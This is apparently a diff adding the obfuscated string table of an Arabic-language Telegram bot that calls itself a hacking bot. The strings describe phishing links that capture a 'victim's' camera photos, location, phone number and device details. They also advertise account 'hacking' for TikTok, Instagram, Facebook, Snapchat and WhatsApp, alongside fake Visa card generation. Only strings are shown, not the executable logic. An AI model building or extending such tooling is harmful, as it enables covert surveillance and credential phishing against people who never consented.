+        'لقد\x20قام\x20ال',
+        '\x20روبوتًا.',
+        'iXRHo',
+        'NABry',
+        'tFDqK',
+        'repeat',
+        'SIGHUP',
+        '\x20اخره\x20لاحق',
+        'span.place',
+        'bxJXN',
+        'XRkTq',
+        'ء\x20من\x20البحث',
+        'KSlmh',
+        'generate_i',
+        'DyByX',
+        'bbOIP',
+        'BvLsy',
+        'كندا\x20🇨🇦',
+        'ال\x20صور.',
+        'vMQpU',
+        'تريد\x20تحويل',
+        'HvOFv',
+        'uypkK',
+        'اختر\x20نوع\x20ا',
+        'error',
+        'me/',
+        'TLeQW',
+        'mEVaE',
+        'أرسل\x20لي\x20اا',
+        'buffer',
+        'لهاتف:\x20',
+        'إسبانيا',
+        'split',
+        '➖\x20اضغط\x20على',
+        'NQxFC',
+        'diqjO',
+        '\x20\x22https\x22.',
+        'JNKKA',
+        '48toLINv',
+        'iVBnk',
+        'HvPTQ',
+        'me/VlP_12',
+        'ViIid',
+        'آمن\x20🟢',
+        'nsvyo',
+        'WrCkk',
+        'yTHQm',
+        'https://ex',
+        'Yjvzv',
+        'JAjMo',
+        'YwuKx',
+        '🇵🇹',
+        '==========',
+        'لم\x20تفتح\x20ال',
+        '/capture?c',
+        'مرحباً\x20بك\x20',
+        '2Wmekyk',
+        'lfwvR',
+        'ها\x20رقمي\x20ول',
+        'dNyAI',
+        'sWVJK',
+        'p-indol.ve',
+        'each',
+        'أوزبكستان\x20',
+        'YqnSI',
+        'أفغانستان\x20',
+        'AZmEE',
+        'دولة\x20غير\x20م',
+        'لاستخراج',
+        'عبر\x20رابط\x20🔒',
+        '?start=',
+        'شتركين:',
+        'RwyTI',
+        'ه\x20الخيارات',
+        'ان\x20تخترقك\x20',
+        'YcDNY',
+        '\x20data.\x20Ple',
+        'qgvmM',
+        'addChannel',
+        'received.',
+        ';q=0.8,en;',
+        'answer_3',
+        'لصور\x20بنجاح',
+        'اتف\x20كاملاً',
+        'أستراليا\x20',
+        'TTsbT',
+        'rVWcA',
+        'evoice.org',
+        '0.00000',
+        'تم\x20إزالة\x20ا',
+        'كولومبيا\x20🇨🇴',
+        'YaeJO',
+        'de_',
+        '/submitVoi',
+        'ابط\x20أدناه\x20',
+        '\x20للمتصفح:\x20',
+        'rJKQI',
+        'فنزويلا\x20🇻🇪',
+        'لوحة\x20التحك',
+        'qHCxM',
+        'UoiJM',
+        '🎮\x20ابدأ\x20الل',
+        'instagram',
+        'م\x20الهاتف\x20☎️',
+        'ion/xml;q=',
+        'ال\x20رابط\x20صح',
+        'تم\x20إضافة\x20ق',
+        'vnOIS',
+        'بلغاريا\x20🇧🇬',
+        's.json',
+        'slice',
+        'VkDsv',
+        'أرسل\x20الاسم',
+        'body-parse',
+        'trim',
+        'TtTad',
+        'DlxqZ',
+        'ه\x20بواسطة\x20ا',
+        'ام\x20بنجاح.',
+        'me/+oo7CRq',
+        'الأرجنتين\x20',
+        'جرب\x20دوله\x20م',
+        'gPqmO',
+        'xttospeech',
+        'KrnfX',
+        'د\x20الأنوية:',
+        'WQcVI',
+        'قطر\x20🇶🇦',
+        'غير\x20معروف',
+        '➖\x20رقم\x20الها',
+        '\x20كل\x20الازرا',
+        'lookup',
+        'checking',
+        'خطير\x20جداً\x20',
+        'بط\x20دعوة',
+        'get_link_',
+        '/getName',
+        'CCAKC',
+        'xWLXR',
+        'tiktok.com',
+        'axlHD',
+        'اختراق\x20تيك',
+        'lGDcd',
+        'jzqWa',
+        'فيتنام\x20🇻🇳',
+        'bksZD',
+        'gram:',
+        'إزالة\x20قناة',
+        'ttlnG',
+        '\x0a👤\x20معرف\x20ال',
+        'er.glitch.',
+        'kRhrd',
+        'Android\x2010',
+        '\x20Visa...\x0a[',
+        'عروفة',
+        'now',
+        'lErtS',
+        'message_id',
+        '\x20في\x20جهاز\x20ا',
+        'XnURR',
+        'ت\x20بنات\x0aخلف',
+        'ك\x20حظره:',
+        'مستخدم\x20لإز',
+        'العراق\x20🇮🇶',
+        'KJxeY',
+        'code',
+        'poORY',
+        'zdehL',
+        '7770066795',
+        '.mp4',
+        'و\x20حاول\x20مره',
+        '🇷🇸',
+        'zcmvR',
+        'VWLGJ',
+        'iEeHF',
+        'OBlpr',
+        'Margq',
+        '&type=tikt',
+        'الصيغة:\x20id',
+        'المزيد',
+        'yDvpG',
+        'لف\x20الشخصي:',
+        'لضحيه\x0a:\x20',
+        '\x20الذكاء\x20ال',
+        'YSXTG',
+        'com/answer',
+        'ynthesize',
+        'ated-drift',
+        'NsJLQ',
+        'تحويل\x20النص',
+        '📞\x20إرسال\x20جه',
+        'إستونيا\x20🇪🇪',
+        'unlinkSync',
+        'ءة\x20ملف\x20الق',
+        'يح\x20يبدأ\x20بـ',
+        'ar-SA',
+        'ليتوانيا\x20🇱🇹',
+        'المميزات\x20⛔',
+        '\x20🌐\x0a-\x20إصدار',
+        'cel.app/',
+        'oqIKm',
+        'cnVTz',
+        'PidkT',
+        'حدثت\x20مشكلة',
+        'TDPkB',
+        '/start',
+        'للعبة\x20باست',
+        'sendVoice',
+        'لمتصفح:\x20',
+        'edXLA',
+        '.\x20استخدم\x20ا',
+        '\x22scope\x22:\x22p',
+        'ClAOt',
+        'بوت\x20اختراق',
+        'rETMg',
+        'length',
+        'Iqtyo',
+        '.mb-3',
+        'لى\x20محطات\x20ا',
+        'PRprS',
+        'إرسال\x20إذاع',
+        'KxmdZ',
+        'UXvCL',
+        '🤣🤣🤣🤣',
+        'NEVYp',
+        'WebKit/537',
+        'r_choice',
+        'rcel.app/',
+        'FbrmI',
+        '/xx',
+        'LqFFt',
+        'السنغال\x20🇸🇳',
+        '\x0a\x20\x20\x20\x20\x20\x20\x20\x20',
+        'مؤقتة.',
+        '\x20🔄\x0a-\x20عمق\x20ا',
+        'JvTBl',
+        'جداً\x20لا\x20تق',
+        'يرجى\x20بدء\x20ا',
+        'bYQmo',
+        'ank',
+        'ZZXff',
+        'nAvailable',
+        '\x20📱\x0a-\x20الذاك',
+        'country',
+        'طناعي:',
+        '_6tJtI',
+        'WmYfW',
+        'jRUyp',
+        '\x20فاير\x20👾',
+        'OiKQx',
+        'dQaft',
+        'gnvWK',
+        'ر\x20أدناه\x20لا',
+        'QHwAu',
+        '\x20على\x20صورة\x20',
+        'onText',
+        'اليونان\x20🇬🇷',
+        'listen',
+        '\x20:\x20`',
+        'chat',
+        '\x20زخرفته.',
+        '⚠️:\x0a',
+        'ي\x20ع\x20الكثير',
+        'ه\x20بواسطة\x20ت',
+        '\x20⚙️\x0a-\x20لغة\x20ا',
+        'mrSnR',
+        'Zsfup',
+        '-\x20بوت\x20بحث\x20',
+        'ar-EG,ar;q',
+        'zLlCa',
+        'لم\x20أتمكن\x20م',
+        'سنغافورة\x20🇸🇬',
+        'UcyPp',
+        'uHzlP',
+        'thCnA',
+        'HVjNQ',
+        'بريطانيا',
+        '\x20غير\x20متوفر',
+        '🇲🇷',
+        'rXSKo',
+        'ناة\x20الاشتر',
+        'https://t.',
+        'BnoJB',
+        'uVAtK',
+        'https://ap',
+        'FJpjT',
+        'MJHuV',
+        'خطأ\x20أثناء\x20',
+        'ZPrrk',
+        'wHxyv',
+        'tor',
+        'رف\x20المدخل.',
+        'k\x20:*\x20`',
+        'اكتب\x20لي\x20رس',
+        'male',
+        '\x20النقاط\x20ال',
+        'https',
+        'FvnTu',
+        'redirect',
+        '7065665133',
+        'form-data',
+        'qnrLG',
+        'AHMhR',
+        'دم\x20VIP',
+        'ExIkn',
+        'الناتج:\x20',
+        'eHNyM',
+        'يه\x20الاصيله',
+        'لرابط\x20إليك',
+        'موزمبيق\x20🇲🇿',
+        'اختراق\x20فيس',
+        'from',
+        'url',
+        'add_names',
+        'mXkRF',
+        'text/html,',
+        'ره\x20اخره',
+        'https://re',
+        'creationTi',
+        'An\x20error\x20o',
+        'DbIHW',
+        '🇳🇿',
+        'ماليزيا\x20🇲🇾',
+        'inkId',
+        'Uncaught\x20E',
+        'ستخدم:\x20غير',
+        ',\x20\x27',
+        'لقد\x20تم\x20اخت',
+        '\x20المحظور\x20م',
+        'IfSmh',
+        '\x20أثناء\x20إرس',
+        'hMlUj',
+        'kcPQM',
+        'uery',
+        'ع\x20اضافة\x20فا',
+        'تغيير_الرق',
+        'hBJqN',
+        'مصر\x20🇪🇬',
+        'يذ\x20/start:',
+        'Areti',
+        'ل\x20بالخادم.',
+        'pLiIz',
+        '\x20الأرقام:\x20',
+        'answer',
+        'يا\x20🇿🇦',
+        'rJech',
+        'Suahc',
+        'إختراق\x20فري',
+        'تم\x20التحقق\x20',
+        'Bank\x20of\x20Am',
+        'تف\x20☎️\x20:\x20`',
+        '🇱🇧',
+        'حث.',
+        ')\x20AppleWeb',
+        'to\x20generat',
+        '.responsiv',
+        'عبر\x20الرابط',
+        'بنين',
+        'meKxi',
+        'YszbM',
+        'zmXoG',
+        'إنشاء\x20📅\x20:\x20',
+        'rGDgg',
+        '\x20أثناء\x20محا',
+        '00%',
+        '\x0a\x20\x20\x20\x20\x20\x20\x20\x20•',
+        'إرسالها.',
+        'مشبوه\x20🟠',
+        'ike\x20Gecko)',
+        'xception:',
+        'mWpvW',
+        'tgme_usern',
+        'Zhxpd',
+        'eech',
+        'البرتغال\x20🇵🇹',
+        'أنغولا\x20🇦🇴',
+        'k.html',
+        '\x27m*\x20[™](t.',
+        'IjrFv',
+        'hing\x20radio',
+        'موريتانيا\x20',
+        'هاتف\x20هذا\x20ق',
+        'get',
+        'userId',
+        'ميله\x20ومحرج',
+        'iTrNo',
+        '\x20المراقبه\x20',
+        'ل\x20على\x20المن',
+        '▓▓▓▓░░░░░░',
+        'glitch',
+        'xDhHj',
+        'results',
+        'GcQxJ',
+        '\x20رابط\x20لالت',
+        'bTxnH',
+        's\x20for\x20chat',
+        'رير\x20🧠',
+        'أرسل\x20حلمك\x20',
+        'qPFUA',
+        '\x20الرسالة.\x20',
+        'orig',
+        'تركمانستان',
+        'Pyyar',
+        'ن\x20🇩🇴',
+        '⚠️\x20حدث\x20خطأ\x20',
+        'MOeKw',
+        '\x20🇰🇬',
+        'بلوتوث:\x20',
+        'اختراق\x20الك',
+        'ل\x20مره\x20اخرى',
+        'IT\x20-\x20VISA\x20',
+        'triple',
+        'سلوفاكيا\x20🇸🇰',
+        'عمان\x20🇴🇲',
+        'clplZ',
+        '📤\x20فيديو\x20تم',
+        'language',
+        'ice.glitch',
+        'EwCZI',
+        'صطناعي\x20الش',
+        '.\x20يمكنك\x20تج',
+        'xsqrR',
+        'phoneNumbe',
+        'krfRB',
+        'KgpsE',
+        'قناة,رابط\x20',
+        'eKEHC',
+        'فذ\x20',
+        'FXZvH',
+        'g.html',
+        'networkTyp',
+        'ZusBz',
+        'answer_2',
+        'BrFGo',
+        'ekhvQ',
+        'aSDja',
+        'وقع\x20📍',
+        'me/Almunha',
+        '5Iw5wkVItL',
+        'biaxY',
+        'الكويت\x20🇰🇼',
+        'ages?n=',
+        'MntXy',
+        '▓▓▓▓▓▓░░░░',
+        'message',
+        'ing\x20photos',
+        '\x20الرسائل:',
+        'ndjRu',
+        '[▓▓▓▓▓▓▓▓▓',
+        'DyQnC',
+        'total_coun',
+        'خدمة:\x20',
+        'fvatz',
+        'OZNQe',
+        'kjkJK',
+        '/getLocati',
+        'ب\x20شات\x20⭐',
+        'صوت\x20ذكر',
+        'TCtYR',
+        'عوة',
+        'RKfGi',
+        'لبوت\x20إلى\x20م',
+        'JIvPA',
+        'تم\x20إضافة\x20ا',
+        'اقع\x20💣',
+        '/?page=',
+        'lorJE',
+        'WmJDg',
+        'BweDU',
+        '\x20📏\x0a-\x20إصدار',
+        'avif,image',
+        'hing\x20user\x20',
+        'صله\x20اضع\x20في',
+        'dotenv',
+        '\x20الثانية)\x0a',
+        'JzHcl',
+        'لذي\x20رسلك\x20ه',
+        'أنثى',
+        'ifKyy',
+        'أوغندا\x20🇺🇬',
+        'الراديو\x20📻',
+        'hsSpA',
+        'صيد\x20يوزرت\x20',
+        'LNcqO',
+        'أوكرانيا\x20🇺🇦',
+        'لم\x20يتم\x20إرس',
+        'جزر\x20كايمان',
+        'ال\x20الرابط\x20',
+        '/g.html?ch',
+        'ابه\x20تلجرام',
+        'mXDMw',
+        '\x20الكثير\x20من',
+        'rification',
+        'GYhfH',
+        'static',
+        '&data={\x22op',
+        'sQxrT',
+        '\x20ملف\x20🔒',
+        'YpXBl',
+        'ابط\x20لإضافة',
+        'ماء',
+        'PQwDl',
+        'للمسية:\x20',
+        'BCEOR',
+        '7oxkoPuxqz',
+        'post',
+        'بوليفيا\x20🇧🇴',
+        'اب\x0aافتيارا',
+        'RKJnc',
+        '🇨🇳',
+        'الضحيه\x20📲',
+        'QdFTn',
+        'ماليزيا\x20',
+        'تم\x20استخدام',
+        'القناة\x20الت',
+        'TlLJm',
+        'لبوت.',
+        '\x20لنه\x20تم\x20فح',
+        'nOdyc',
+        'nnel',
+        'JrqYQ',
+        'toLowerCas',
+        'tDSen',
+        'fari/537.3',
+        'السويد',
+        'entries',
+        'cMKVB',
+        '\x20مشاركتها.',
+        'بنين\x20🇧🇯',
+        'j1u7p1lXXG',
+        '\x20Mobile\x20Sa',
+        'ZuUbW',
+        'المكسيك\x20🇲🇽',
+        'zwLbn',
+        'fetch\x20visa',
+        'من\x20القائمة',
+        'on...\x0a[░░░',
+        '\x20وفتحها\x20مج',
+        'لزر\x20لبدء\x20ص',
+        '0\x20(Linux;\x20',
+        'lo.html',
+        '❓\x20لا\x20أعرف',
+        '🇰🇲',
+        'ydYwa',
+        'gQBbo',
+        'إندونيسيا\x20',
+        'com/game',
+        'غيرنزي\x20🇬🇬',
+        'rygbN',
+        '🇧🇯',
+        'تح\x20المميزا',
+        '\x20•\x20تفاصيل\x20',
+        'QUtsK',
+        'جرب\x20دوله\x20ا',
+        'me/lTV_l/3',
+        'vSmVI',
+        'attempts',
+        'get_number',
+        'gqDPN',
+        'fAtzY',
+        'l,applicat',
+        'cleanuri',
+        'ولة\x20الحصول',
+        'date',
+        'EsNRZ',
+        'جاري\x20اخترا',
+        'اسم_الدولة',
+        'mgdlA',
+        'ctgln',
+        'GAHmN',
+        'LdJaB',
+        'ناء\x20الاتصا',
+        'NqbuI',
+        'إضافة\x20أسما',
+        '\x20عاليه\x20🖼',
+        '\x20استخدام\x20ا',
+        'sendMessag',
+        'network',
+        'ساحل\x20العاج',
+        'ge_details',
+        'Rofon',
+        'uAFlU',
+        'FTQbZ',
+        'aCSaW',
+        'e\x20Visa!*',
+        'لهرسك\x20🇧🇦',
+        'لرابط:\x20',
+        '\x20•\x20التصنيف',
+        '\x20المطور',
+        'فعل.',
+        'ban_user',
+        'أرسل\x20لي\x20را',
+        'AoPld',
+        '10mb',
+        '\x20الضحيه\x20بد',
+        'مستخدم:\x20',
+        'فلسطين\x20🇵🇸',
+        'راقبه.....',
+        'cxPHS',
+        '\x20📊\x0a-\x20دقة\x20ا',
+        'MOzDj',
+        'arvti',
+        'بريطانيا\x20🇬🇧',
+        'ta\x20found\x20o',
+        'لومات\x20المس',
+        'مالطا\x20🇲🇹',
+        'اكرة\x20المؤق',
+        '.36\x20(KHTML',
+        'child_proc',
+        'mdRZqoXRZ_',
+        'TMgix',
+        '🔍\x20يتم\x20فحص:',
+        'vipUsers',
+        'EDIFm',
+        'eText',
+        'pcoXd',
+        'كامرات\x20في\x20',
+        'foAAQ',
+        'فرنسا',
+        'وت\x20مجاني.',
+        'wBzFz',
+        'ZFJCU',
+        'CKYOl',
+        'VxnNH',
+        'MoCIK',
+        '`\x0a*[-]\x20Exp',
+        'نيوزيلندا\x20',
+        'EvEgm',
+        'BYKZP',
+        'ceive-smss',
+        'غوام\x20🇬🇺',
+        'luxon',
+        'جزر\x20فارو\x20🇫🇴',
+        '&duration=',
+        'kxcUF',
+        'KxATT',
+        '`\x0a*[-]\x20Car',
+        'لمعرفة\x20نقا',
+        'Qqcok',
+        'peg',
+        'حث\x20عن\x20الصو',
+        'sCnMN',
+        ':*\x20',
+        'waiting_fo',
+        ',\x20like\x20Gec',
+        'Frequency',
+        'شبه\x20ثلاثية',
+        'فنلندا\x20🇫🇮',
+        'اول\x20مره\x20اخ',
+        'ck/:linkId',
+        'إلغاء\x20اشتر',
+        'YhyCH',
+        'igned-exch',
+        '\x20يوزرات\x20مح',
+        'me/)\x20\x0a*Pre',
+        'ثور\x20على\x20اس',
+        'append',
+        'acarL',
+        'تلجرام\x20🪝',
+        'yHuBg',
+        'ي\x20كلمة\x20الب',
+        'ية\x20عبر\x20راب',
+        '-\x20نوع\x20الات',
+        '📸\x20صورة\x20تم\x20',
+        'التفسير:',
+        'body',
+        'uSUsl',
+        'حظورين:',
+        'JfCPn',
+        'لقد\x20تم\x20وصو',
+        'ck:',
+        'الكثير\x20من\x20',
+        'الجبل\x20الأس',
+        'params',
+        'duSRq',
+        '/s.html?ch',
+        '🇦🇷',
+        '🇪🇨',
+        'ADTln',
+        'اختراق\x20بث\x20',
+        'وفتح\x20الميز',
+        'bONIS',
+        '\x20🔒\x0a-\x20نطاق\x20',
+        'number',
+        '▓▓░░░░░░░░',
+        'اولة\x20مرة\x20أ',
+        'nNvDP',
+        'خطأ.',
+        'holder.tex',
+        'wgobJ',
+        'اب\x20لفك\x20الح',
+        'فحص\x20الرابط',
+        'countries',
+        'lution',
+        'cfuXa',
+        'apJLl',
+        'hotos:\x20',
+        'حقق\x20من\x20حال',
+        '`\x0a*[-]\x20Cou',
+        'oObgN',
+        'INeTS',
+        'get_love_m',
+        'toLocaleTi',
+        'OhzhL',
+        'LyWZD',
+        'nel',
+        'تم\x20انشاء\x20ر',
+        'zexIY',
+        'لديك\x20حاليً',
+        'ي:\x20',
+        'yIdEH',
+        'online',
+        'uVqYM',
+        'https://fa',
+        'أستراليا\x20🇦🇺',
+        'أمريكا',
+        'grnvx',
+        'session',
+        'tos',
+        '🇦🇫',
+        '🇫🇷',
+        'KxcCI',
+        '\x20وظهر\x20أنه\x20',
+        'البرازيل\x20🇧🇷',
+        'mzoXS',
+        'تاريخ_الإن',
+        'deleteMess',
+        's.html',
+        'otos.clari',
+        'EWafe',
+        'i.html',
+        'checked',
+        'ZrgIJ',
+        'KXGAD',
+        'TfFGl',
+        'ير\x20هذا\x20الر',
+        'semi_quad',
+        'وخاصه\x20اذا\x20',
+        'ميع\x20أي\x20نقا',
+        'ي\x20تريد\x20إزا',
+        'إسبانيا\x20🇪🇸',
+        'بنجاح\x20✅',
+        'امرا\x20الأما',
+        'FZxYq',
+        'rm-urlenco',
+        'user',
+        'ggZhz',
+        '➖\x20وقت\x20الإن',
+        'صوت\x20أنثى',
+        '\x20الحصول\x20عل',
+        'polling_er',
+        'nvite',
+        'remove_vip',
+        'فرنسا\x20🇫🇷',
+        'أدناه\x20للبح',
+        '\x20:\x20@',
+        'ية\x20تحديد\x20ا',
+        '\x20دخول\x20شخص\x20',
+        'حدث\x20خطاء\x20ا',
+        'kjpbu',
+        'oFxav',
+        'exit',
+        'فنلندا',
+        '\x20الرابط:\x20',
+        'wAXlP',
+        'البحث\x20عن\x20ص',
+        'DFJJI',
+        'JvLdK',
+        'RiHTW',
+        'gender',
+        '000',
+        'ئمة\x20الاشتر',
+        'تفسير\x20حلم\x20',
+        'https://fo',
+        'OsbWd',
+        '/webp,imag',
+        '1kNNPU6RVm',
+        'kjtXY',
+        'بيرو\x20🇵🇪',
+        'jrfSr',
+        'Loobk',
+        'إيطاليا\x20🇮🇹',
+        'آيسلندا\x20🇮🇸',
+        'تم\x20الصيد\x20ب',
+        'XCgki',
+        'deexact/',
+        'ختيار\x20نوع\x20',
+        'WWlwC',
+        'arezg',
+        'اله\x20طويله\x20',
+        'EyZIG',
+        'pLUWl',
+        'DUkHp',
+        'qbBpl',
+        'GWoOi',
+        'd\x20Type\x20:*\x20',
+        'جزر\x20القمر\x20',
+        '\x20المميزات\x20',
+        'سوريا\x20🇸🇾',
+        'Loading\x20Ra',
+        '/124.0.0.0',
+        'تم\x20حذف\x20الم',
+        'No\x20visa\x20da',
+        '\x20الجهاز',
+        'CNEvI',
+        'type',
+        'bluetoothS',
+        '\x20📡\x0a-\x20إمكان',
+        'ain\x20later.',
+        'البرازيل\x20',
+        'NPWcd',
+        '🤔\x20*السؤال:',
+        'php',
+        '/xx.html?c',
+        'طك.',
+        '\x20إلى\x20صوت\x20🔄',
+        'colorDepth',
+        'jjZLZ',
+        'لراديو.',
+        'تجميع\x20النق',
+        'LTdlf',
+        '.msg\x20span',
+        'GAvrS',
+        'memoryStor',
+        'app/',
+        'غواتيمالا\x20',
+        'rning-anim',
+        'toString',
+        'ObYQF',
+        'GTfDq',
+        'qGFta',
+        'https://mo',
+        'snapchat.c',
+        '\x20الرجاء\x20تغ',
+        'الصور\x20الرا',
+        'بط\x20جديد\x20',
+        'تشيلي\x20🇨🇱',
+        'نيكاراغوا\x20',
+        'sWaRo',
+        'غير\x20قابل\x20ل',
+        'Citibank',
+        '\x20نقطة\x20للوص',
+        'erica',
+        'valid',
+        'zLbnN',
+        'الخادم\x20يعم',
+        'ختلفه\x20او\x20ح',
+        'بوتسوانا\x20🇧🇼',
+        'urlencoded',
+        'HkjZm',
+        'اصطناعي\x20🤖',
+        'then',
+        'voice',
+        'سم\x20الحساب:',
+        'ppCuh',
+        'uqnWR',
+        'wXLwA',
+        'qTHdM',
+        'توباغو\x20🇹🇹',
+        'هولندا',
+        '\x20النكتة.\x20ا',
+        'FvMpM',
+        'add',
+        'عشوائية',
+        'قع\x20والبرام',
+        'me/ZI0_bot',
+        'ناء\x20إرسال\x20',
+        '-100205070',
+        'iJbXk',
+        'uorescent-',
+        'امرا\x20الخلف',
+        'add_channe',
+        'nATjx',
+        'clUcf',
+        'r.html',
+        'xRsGO',
+        'أسماء\x20المس',
+        'pUshU',
+        'بواسطة\x20الذ',
+        'https://de',
+        'GTknr',
+        'الرسالة\x20رق',
+        'رسال\x20رسالة',
+        'multer',
+        'Generate\x20V',
+        'en-US,en;q',
+        '📤\x20صورة\x20تمت',
+        'XjsxF',
+        'snXKX',
+        'xiqEj',
+        'حدث\x20خطأ\x20:\x20',
+        'lhjMx',
+        'rif2bot?st',
+        'on...\x0a[▓▓░',
+        'تم\x20الانتها',
+        'swycT',
+        'rshq_insta',
+        'countryCod',
+        'cczdW',
+        'ليوزرات:',
+        'menu',
+        'ElKHt',
+        'UWnjr',
+        'stringify',
+        'hostname',
+        'UFJCY',
+        'upfku',
+        'هونغ\x20كونغ',
+        '\x20أثناء\x20جلب',
+        'utu.be',
+        'qERou',
+        'تم\x20إرسال\x20م',
+        '\x20Chrome/11',
+        'لاوس\x20🇱🇦',
+        'touchSuppo',
+        '&type=inst',
+        'fGUXC',
+        'جمع\x20معلوما',
+        'Error\x20occu',
+        'SSoOX',
+        'تايوان\x20🇹🇼',
+        'sion',
+        'كوريا\x20الشم',
+        'XMLHttpReq',
+        '🇵🇷',
+        'خرى\x20لاحقًا',
+        'battery',
+        'userLink',
+        '\x20كـ\x20VIP.',
+        'tWkVI',
+        'راق',
+        '\x20آخر\x20تحديث',
+        'rm?chatId=',
+        'clck',
+        'تفسير',
+        'lVjiV',
+        'zcATB',
+        'OSOvK',
+        'xzHkI',
+        'تم\x20تحويل\x20ا',
+        'son',
+        't.me',
+        'ئعة\x20مثل\x20\x0aا',
+        'NaN',
+        'pHFis',
+        'تم\x20إرسال\x20ا',
+        'ة,رابط\x20الد',
+        'APkCy',
+        'min',
+        'ظره:',
+        'PlBeh',
+        '/getNam',
+        'https://ch',
+        'rxMmi',
+        'ffkqU',
+        '\x20تلقائيًا.',
+        'الذي\x20يمكن\x20',
+        'nKESB',
+        '[▓▓▓▓░░░░░',
+        'ing\x20Telegr',
+        'vWkJH',
+        'تفسير\x20الأح',
+        'hwUDK',
+        '\x20🖥️\x0a-\x20إصدار',
+        'Mmgng',
+        'xbiho',
+        'nedXJ',
+        'هونغ\x20كونغ\x20',
+        'lmuDh',
+        'rnroJ',
+        'جعلته\x20مشبو',
+        '_pins/?q=',
+        'bott',
+        '\x20for\x20chatI',
+        'ca.html',
+        '.com',
+        '1.api.radi',
+        'https://ww',
+        'OVcJM',
+        'KeUsD',
+        '\x20🇹🇲',
+        'شرح\x20البوت\x20',
+        'ظر\x20عن\x20رقمي',
+        'pLGla',
+        'JFOIs',
+        'اطك.',
+        'اختراق\x20سنا',
+        'TqlPr',
+        'مرحباً!\x20اض',
+        'ata:',
+        't-break',
+        'om/v1/chat',
+        '\x20المطور\x20👨‍🎓',
+        'ue\x20:*\x20`',
+        'EEctd',
+        'linkId',
+        'EBIqp',
+        'QYXJg',
+        'طات\x20متاحة\x20',
+        'osVersion',
+        'dKayQ',
+        'wvfmE',
+        'فه\x20ولكن\x20لا',
+        'xt...',
+        'get_photo_',
+        'ل\x20النص\x20إلى',
+        '░░░░░░░░]\x20',
+        '/so',
+        'لاتفيا',
+        'AWNqc',
+        'زيمبابوي\x20🇿🇼',
+        'lhLZk',
+        'kNkYe',
+        'IYelV',
+        'XDxOI',
+        'د\x20الازرق\x20🧞‍♂️',
+        'ook',
+        'gram',
+        'w.pinteres',
+        'JsJHu',
+        'eReplyMark',
+        'countries_',
+        '✅\x20نعم',
+        'السؤال:\x20',
+        'لقد\x20قمنا\x20ب',
+        'deviceInfo',
+        '\x20أسماء\x20الم',
+        'رى\x20لاحقًا.',
+        'لوكسمبورغ\x20',
+        '\x20قم\x20في\x20تعي',
+        '9916',
+        'تم\x20تجاهل\x20ض',
+        'TKFDb',
+        'SkFeS',
+        '\x20الذي\x20تريد',
+        'WiWpG',
+        '▓▓▓▓▓▓▓▓▓▓',
+        'VgDyD',
+        'اق\x20وتساب\x0a:',
+        'ل\x20وهمي\x20💌',
+        '🇬🇧',
+        'اط.',
+        'تخدم:\x20',
+        'ying\x20with\x20',
+        'uuid',
+        'bio',
+        'بنما\x20🇵🇦',
+        'اختر\x20الدول',
+        'CFiiM',
+        'lastUpdate',
+        'المؤقت:',
+        '9958',
+        '\x20الرابط\x20بش',
+        'ستخدم:\x20',
+        'خل\x20إلى\x20الر',
+        'كوريا\x20الجن',
+        'النهائية:',
+        '\x0a📊\x20*التقدم',
+        '\x20الحساب:*\x0a',
+        'أمر\x20/free\x20',
+        'set_free',
+        't.me/',
+        'لجميع\x20المو',
+        'eed\x22:true,',
+        'sendFile',
+        'callback_q',
+        'الملف\x20الشخ',
+        'wnlXy',
+        'hYOjh',
+        'ة\x20سيتم\x20فتح',
+        'keys',
+        'بصوت\x20',
+        'ton\x20below\x20',
+        'EsoTq',
+        'map',
+        'لم\x20يتم\x20الت',
+        'AMlKY',
+        'book',
+        'تنزانيا\x20🇹🇿',
+        'على\x201\x20نقطة',
+        'Invalid\x20re',
+        'VPVra',
+        'محطات\x20الرا',
+        'ZMgbt',
+        'القيم\x20المط',
+        'المستخدم\x20',
+        'nEoYM',
+        'BTxUG',
+        'MBHCO',
+        'seWwkhTzrZ',
+        'م\x20مستخدم',
+        'QTtZM',
+        'لذي\x20تريد\x20ف',
+        'VhEcv',
+        'readdirSyn',
+        'member',
+        'play',
+        'aOTjq',
+        'السودان\x20🇸🇩',
+        'lllTTTYYYI',
+        'QKxys',
+        'PpcjW',
+        'دفوع.',
+        '/ca',
+        'XUxTx',
+        ']\x200%',
+        'quad',
+        'ception',
+        'xquGA',
+        'SjMTY',
+        'gpt-3.5-tu',
+        'ور\x20ابحث\x20عن',
+        'nIRav',
+        'sJwBt',
+        'female_voi',
+        'UQqoh',
+        '\x20🧠\x0a-\x20الذاك',
+        'com',
+        'VVjwe',
+        'صطناعي\x20🤖',
+        'BhLPi',
+        'pfvtc',
+        'شخص\x20جديد\x20د',
+        'ية\x20📷',
+        'لهاتف\x20يشحن',
+        'أذربيجان\x20🇦🇿',
+        'ه\x20فك\x20وتساب',
+        'name_propo',
+        'qNhqZ',
+        'existsSync',
+        '_رقم',
+        'القائمة:\x20',
+        'لنسخها.',
+        '\x22,\x22redux_n',
+        'FcTsL',
+        'gSrTU',
+        'بولندا\x20🇵🇱',
+        'YrjWr',
+        'kvfbSITh',
+        'رجيه\x20لكتشا',
+        'سويسرا\x20🇨🇭',
+        'ك\x20VIP',
+        'GFhql',
+        'rmFfF',
+        'AkgFs',
+        'Mozilla/5.',
+        'ة\x20في\x20',
+        'e\x27,\x20\x27',
+        'الرجاء\x20توف',
+        'ont/:linkI',
+        'ليبيا\x20🇱🇾',
+        'lP_12',
+        'CJeyb',
+        'زيد\x20من\x20الص',
+        'يات\x0aتصاميم',
+        '\x20لمعرفة\x20نق',
+        'array',
+        'includes',
+        'اليمن\x20🇾🇪👑',
+        'age',
+        'Umyms',
+        'الكاميرون\x20',
+        'Generating',
+        'نكتة',
+        'PFFwZ',
+        'CqvQC',
+        'Ruwuw',
+        'coolnames.',
+        '/mm',
+        'message:',
+        'UAxSv',
+        'phone_numb',
+        'qmbwL',
+        'KHFkJ',
+        'ejection',
+        'EEfEU',
+        '\x20هذا\x20الراب',
+        'لم\x20يتم\x20اخت',
+        'sApur',
+        'ABYJT',
+        'neNumber',
+        'لا\x20توجد\x20مح',
+        'Received\x20p',
+        'افته\x20كـ\x20VI',
+        'أذربيجان\x20',
+        '\x20و\x20الحذر\x20م',
+        'اعي:\x20',
+        'splice',
+        'dLsDo',
+        'rcZWG',
+        '░]\x2050%',
+        'avOqT',
+        'getChat',
+        '\x20المتصفح:\x20',
+        'vert\x20this\x20',
+        'cocqZ',
+        'vvEky',
+        'request_co',
+        'ضحيه\x20في\x20اد',
+        'AOfLU',
+        'Verificati',
+        'vMxJL',
+        '(\x27signatur',
+        '🔗\x20توليد\x20را',
+        'الإكوادور\x20',
+        'جيبوتي\x20🇩🇯',
+        'ضغط\x20على\x20هذ',
